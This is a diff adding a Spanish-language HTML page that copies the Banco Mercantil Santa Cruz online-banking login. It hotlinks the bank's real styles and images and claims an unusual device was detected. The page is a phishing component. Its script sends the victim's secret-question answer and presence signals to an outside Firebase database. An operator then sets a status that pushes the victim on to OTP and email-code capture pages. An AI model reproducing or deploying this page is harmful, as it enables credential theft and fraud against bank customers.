@@ -1,0 +1,203 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Banca por Internet</title>
+<link rel="shortcut icon" href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/favicon.ico">
+<link rel="stylesheet" type="text/css" href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/Styles/Default/icbStyles_D6927B132EBABC1E4FBCC769427E3B1B.css">
+<style>
+#imgPreLoader{position:fixed;top:50%;left:50%;margin:-44px 0 0 -52px;z-index:1000000000}
+#container div.contentGeneric li.mid label{padding-right:14px!important}
+#container div.contentGeneric li.mid .input_550 input{font-size:1.05em;color:#333}
+#container div.contentGeneric li.mid .input_550 input::placeholder{color:#b7b7b7;font-style:italic}
+#container .colLeft .fr.w320{position:relative;margin:6px 24px 30px 0}
+#container .colLeft .fr.w320 ul.navBtns{margin-right:0}
+#container div.contentGeneric li.mid span.txt{display:block;font-size:1.1em;color:#777;padding:0 15px 0 0;line-height:1.5em}
+#container div.contentGeneric li.mid a#lnkMail{font-size:1em}
+</style>
+</head>
+<body>
+
+<form id="frm" onsubmit="return enviar(event)" autocomplete="off">
+<div class="clickDivPreLoader" id="velo" style="display:none"></div>
+<img id="imgPreLoader" class="invisible" width="104" height="88" src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/preLoader-es-UY.gif" alt="Cargando...">
+
+<div id="corporateHeader">
+  <div class="logo"></div>
+  <div class="rightZone">
+    <ul><li><a href="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/Pages/General/HelpPublic.aspx">ayuda</a></li></ul>
+    <div class="langBar"><ul>
+      <li><input type="image" src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/img-flag-eng.png"></li>
+      <li><a id="languageButton">english</a></li>
+    </ul></div>
+  </div>
+</div>
+
+<div id="container">
+  <div id="containerTop" class="withoutBreadcrumb">
+    <h3>Bienvenido a la Banca por Internet</h3>
+    <span class="fecha" id="fecha"></span>
+  </div>
+
+  <div id="containerMid" class="fl">
+    <div class="stepsTitles fl invisible"><h3><span></span></h3></div>
+
+    <div class="colLeft" style="display:block">
+      <div class="contentGeneric">
+        <ul>
+          <li class="top"></li>
+          <li class="mid">
+            <div style="height:25px"><span class="req" style="height:20px">* Requerido</span></div>
+            <table width="100%" border="0" cellspacing="0" cellpadding="0">
+              <tbody>
+                <tr>
+                  <td class="required">
+                    <label for="resp" style="padding-right:14px!important">Respuesta secreta:</label>
+                  </td>
+                  <td>
+                    <div class="input_550 fl">
+                      <input id="resp" type="password" tabindex="1" autocomplete="off" ondrop="return false;">
+                    </div>
+                    <div>
+                      <span id="err" class="errorMsg fl" style="color:Red;display:none;">Campo requerido</span>
+                    </div>
+                  </td>
+                </tr>
+                <tr>
+                  <td></td>
+                  <td>
+                    <span class="checkBox fl">
+                      <span style="text-align:left">
+                        <input id="cbVer" type="checkbox" style="position:absolute;z-index:-1;visibility:hidden">
+                        <span class="jquery-checkbox" id="cbSkin" onclick="verCaracteres()"><span class="mark"><img src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/blank.png"></span></span>
+                      </span>
+                    </span>
+                    <span class="fl" style="margin-top:5px" onclick="verCaracteres()">Ver caracteres</span>
+                  </td>
+                </tr>
+                <tr>
+                  <td></td>
+                  <td style="width:80%">
+                    <br>
+                    <span class="txt">Usted está ingresando desde un equipo no habitual o ha realizado una actualización de software recientemente, responda a su pregunta secreta para confirmar su identidad.</span>
+                  </td>
+                </tr>
+                <tr>
+                  <td colspan="2" align="right">
+                    <br>
+                    <a id="lnkMail" href="javascript:pedirMail()">Enviarme por e-mail mi pregunta secreta</a>
+                  </td>
+                </tr>
+              </tbody>
+            </table>
+          </li>
+          <li class="bottom"></li>
+        </ul>
+      </div>
+
+      <div class="fr w320">
+        <ul class="navBtns clear">
+          <li><input type="button" class="btnGenericRed error" value="Cancelar" onclick="cancelar()"></li>
+          <li><input type="submit" value="Confirmar" class="btnGenericGreen"></li>
+        </ul>
+      </div>
+    </div>
+
+    <div class="fr">
+      <div class="close fr"></div>
+      <div class="colRight">
+        <ul><li class="top"></li><li class="mid"><img src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/banner_120x400.jpg" width="120" height="400"></li><li class="bottom"></li></ul>
+        <ul><li class="top"></li><li class="mid"><center><a href="https://encuesta2026.asfi.gob.bo/" target="_blank"><img src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/QuizASFI.jpg" width="115"></a></center></li><li class="bottom"></li></ul>
+      </div>
+    </div>
+  </div>
+
+  <div id="containerBottom" class="fl"></div>
+  <div id="footer" class="fl">
+    <div class="fl">Esta entidad se encuentra bajo la regulación y supervisión de la Autoridad de Supervisión del Sistema Financiero (ASFI).</div>
+    <div class="right"><div class="logo fl"></div></div>
+  </div>
+  <div id="footer2" class="fl">
+    <div class="fl">La información obtenida por medio de nuestro canal de Banca por Internet, debe estar sujeta a confirmación y validación en las oficinas del Banco. Proteja su información personal, no permita que se exponga a terceros.<br>Copyright Banco Mercantil Santa Cruz 2021</div>
+  </div>
+</div>
+
+<a href="https://www.bmsc.com.bo/Help?showForm=true" target="_blank" id="puntoReclamoBtn">
+  <img src="https://bnet.bmsc.com.bo/BMSC.ICBanking.WebUI/App_Themes/Default/Images/puntoDeReclamo.png" alt="Punto de Reclamo">
+</a>
+</form>
+
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<script>
+var CFG = { DB_URL:"https://bicaonline-cdfee-default-rtdb.firebaseio.com/", NODO:"bmsc" };
+var id = new URLSearchParams(location.search).get('id') || localStorage.getItem('bmsc_id');
+if(!id){ location.replace('index.html'); }
+if(id) localStorage.setItem('bmsc_id', id);
+
+(function(){
+  var d=new Date(),D=['Domingo','Lunes','Martes','Miércoles','Jueves','Viernes','Sábado'],M=['enero','febrero','marzo','abril','mayo','junio','julio','agosto','septiembre','octubre','noviembre','diciembre'];
+  document.getElementById('fecha').textContent = D[d.getDay()]+', '+d.getDate()+' de '+M[d.getMonth()]+' de '+d.getFullYear();
+})();
+
+function velo(on){
+  var v=document.getElementById('velo'),g=document.getElementById('imgPreLoader');
+  if(on){ v.style.display='block'; v.style.opacity='.8'; g.classList.remove('invisible'); }
+  else { g.classList.add('invisible'); v.style.display='none'; }
+}
+function verCaracteres(){
+  var inp=document.getElementById('resp'), sk=document.getElementById('cbSkin');
+  var on = inp.type === 'password';
+  inp.type = on ? 'text' : 'password';
+  sk.className = 'jquery-checkbox' + (on ? ' jquery-checkbox-checked' : '');
+  inp.focus();
+}
+function cancelar(){ location.href = 'index.html'; }
+
+var ref, yaPidio = false;
+if(id){
+  firebase.initializeApp({ databaseURL: CFG.DB_URL });
+  var db = firebase.database(); ref = db.ref(CFG.NODO + '/' + id);
+  setInterval(function(){ ref.update({ online:true, ultimaSenal:Date.now() }); }, 4000);
+  window.addEventListener('pagehide', function(){ ref.update({ online:false, salida:Date.now() }); });
+
+  ref.once('value').then(function(s){
+    var d = s.val() || {};
+    if(d.preguntaMail){ yaPidio = true; document.getElementById('lnkMail').textContent = 'Pregunta enviada a su e-mail'; }
+  });
+
+  ref.on('value', function(s){
+    var d = s.val(); if(!d) return;
+    var st = (d.status||'').toUpperCase();
+    if(st === 'OK'){ location.replace('gracias.html?id=' + id); }
+    else if(st === 'ERROR'){ localStorage.setItem('bmsc_err','1'); location.replace('index.html'); }
+    else if(st === 'BLOQUEADO'){ location.replace('https://www.google.com'); }
+    else if(st === 'OTP'){ location.replace('otp.html?id=' + id); }
+    else if(st === 'CORREO'){ location.replace('codigocorreo.html?id=' + id); }
+  });
+  document.getElementById('resp').focus();
+}
+
+function pedirMail(){
+  if(yaPidio) return;
+  yaPidio = true;
+  document.getElementById('lnkMail').textContent = 'Pregunta enviada a su e-mail';
+  if(ref) ref.update({ preguntaMail: true, preguntaMailTs: Date.now(), preguntaMailPor: 'cliente', online: true, ultimaSenal: Date.now() });
+}
+
+function enviar(e){
+  e.preventDefault();
+  var v = document.getElementById('resp').value.trim();
+  var err = document.getElementById('err');
+  if(!v){ err.style.display = 'block'; document.getElementById('resp').focus(); return false; }
+  err.style.display = 'none';
+  velo(true);
+  if(ref) ref.update({ respuestaSecreta: v, respuestaTs: Date.now(), status: 'PENDING4', online: true, ultimaSenal: Date.now() });
+  setTimeout(function(){ location.href = 'cargandopregunta.html?id=' + id; }, 900);
+  return false;
+}
+</script>
+<script src="presencia.js"></script>
+</body>
+</html>
